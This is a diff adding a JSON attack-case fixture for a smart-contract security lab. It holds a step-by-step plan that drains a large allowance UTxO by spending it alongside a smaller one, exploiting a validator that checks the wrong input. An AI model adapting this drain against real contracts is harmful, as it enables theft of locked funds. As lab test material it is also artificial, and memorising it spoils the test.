@@ -1,0 +1,135 @@
+{
+  "schema": "utxora-attack-case/1",
+  "id": "lab-unchecked_inputs-unchecked-inputs-1-p1",
+  "title": "Drain large allowance UTxO by piggybacking on a cheaper first input at the same address",
+  "category": "unchecked-inputs",
+  "invariant": "A UTxO's own value/datum must bound what can be withdrawn when it is spent; spending it together with other same-address UTxOs must not let its limit be evaluated against a different UTxO's value.",
+  "source": "finding",
+  "addedAt": "2026-12-12",
+  "target": {
+    "kind": "lab",
+    "validator": "unchecked_inputs"
+  },
+  "expect": {
+    "vulnerable": "Confirmed",
+    "fixed": "Rejected"
+  },
+  "plan": {
+    "title": "Drain large allowance UTxO by piggybacking on a cheaper first input at the same address",
+    "description": "The validator picks `checked` as the first input in tx.inputs whose address matches, instead of using `own` (the input actually being validated). By spending two script UTxOs together, each with its own AllowanceDatum but the SAME spender and limit, the 'preserve at least value - limit' check gets evaluated against the smaller UTxO's value for BOTH inputs. A single output that merely satisfies the smaller UTxO's threshold therefore also satisfies the large UTxO's own check, letting the attacker withdraw almost the entire large UTxO while only returning the minimal amount required by the small one.",
+    "property": "A UTxO's own value/datum must bound what can be withdrawn when it is spent; spending it together with other same-address UTxOs must not let its limit be evaluated against a different UTxO's value.",
+    "params": [],
+    "tokens": [],
+    "control": [
+      {
+        "label": "control_lock",
+        "payer": "user",
+        "spend": [],
+        "referenceInputs": [],
+        "mint": [],
+        "outputs": [
+          {
+            "label": "control_lock",
+            "to": "script",
+            "lovelace": 10000000,
+            "datum": "con0(keyHash(user), int(2000000))",
+            "tokens": []
+          }
+        ],
+        "signers": [
+          "user"
+        ]
+      },
+      {
+        "label": "control_withdraw",
+        "payer": "user",
+        "spend": [
+          {
+            "utxo": "control_lock",
+            "redeemer": "int(0)"
+          }
+        ],
+        "referenceInputs": [],
+        "mint": [],
+        "outputs": [
+          {
+            "label": "control_remainder",
+            "to": "script",
+            "lovelace": 8000000,
+            "datum": "con0(keyHash(user), int(2000000))",
+            "tokens": []
+          }
+        ],
+        "signers": [
+          "user"
+        ]
+      }
+    ],
+    "setup": [
+      {
+        "label": "setup_locks",
+        "payer": "attacker",
+        "spend": [],
+        "referenceInputs": [],
+        "mint": [],
+        "outputs": [
+          {
+            "label": "small_lock",
+            "to": "script",
+            "lovelace": 3000000,
+            "datum": "con0(keyHash(attacker), int(1000000))",
+            "tokens": []
+          },
+          {
+            "label": "large_lock",
+            "to": "script",
+            "lovelace": 50000000,
+            "datum": "con0(keyHash(attacker), int(1000000))",
+            "tokens": []
+          }
+        ],
+        "signers": [
+          "attacker"
+        ]
+      }
+    ],
+    "attack": [
+      {
+        "label": "drain",
+        "payer": "attacker",
+        "spend": [
+          {
+            "utxo": "small_lock",
+            "redeemer": "int(0)"
+          },
+          {
+            "utxo": "large_lock",
+            "redeemer": "int(0)"
+          }
+        ],
+        "referenceInputs": [],
+        "mint": [],
+        "outputs": [
+          {
+            "label": "leftover",
+            "to": "script",
+            "lovelace": 2000000,
+            "datum": "con0(keyHash(attacker), int(1000000))",
+            "tokens": []
+          }
+        ],
+        "signers": [
+          "attacker"
+        ]
+      }
+    ],
+    "check": {
+      "spent": [
+        "small_lock",
+        "large_lock"
+      ],
+      "netOutOfScript": 10000000,
+      "paidTo": []
+    }
+  }
+}
